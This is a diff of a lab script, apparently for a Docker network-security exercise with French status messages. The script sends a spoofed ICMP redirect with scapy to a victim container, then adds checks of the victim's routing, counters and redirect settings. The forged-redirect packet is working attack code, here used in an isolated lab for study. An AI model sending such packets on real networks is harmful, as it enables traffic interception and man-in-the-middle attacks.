@@ -51,7 +51,8 @@ from scapy.all import IP,ICMP,TCP,send
 import time
 p=IP(src=\"10.9.0.11\",dst=\"10.9.0.5\")/ICMP(type=5,code=1,gw=\"10.9.0.111\")/IP(src=\"10.9.0.5\",dst=\"192.168.60.5\")/TCP(dport=7070,flags=\"S\")
 [ (send(p,verbose=0),time.sleep(0.5)) for _ in range(40) ]"' || true
-  sleep 7
+  echo "ICMP recu par la victime pendant l'envoi (6s) :"; docker exec victim-10.9.0.5 timeout 6 tcpdump -i eth0 -nn 'icmp' 2>&1 | grep -iE "redirect|ICMP" | head -4 || true
+  echo "compteurs ICMP victime (ligne de valeurs) :"; docker exec victim-10.9.0.5 sh -c "grep '^Icmp:' /proc/net/snmp | tail -1" 2>&1 || true
   echo "route victime -> 192.168.60.5 :"; docker exec victim-10.9.0.5 ip route get 192.168.60.5 2>&1 | head -2 || true
   echo "cache de routage victime :"; docker exec victim-10.9.0.5 ip route show cache 2>&1 | head -5 || true
   echo "accept_redirects victime (all/eth0) :"; docker exec victim-10.9.0.5 sh -c 'cat /proc/sys/net/ipv4/conf/all/accept_redirects /proc/sys/net/ipv4/conf/eth0/accept_redirects' 2>&1 || true
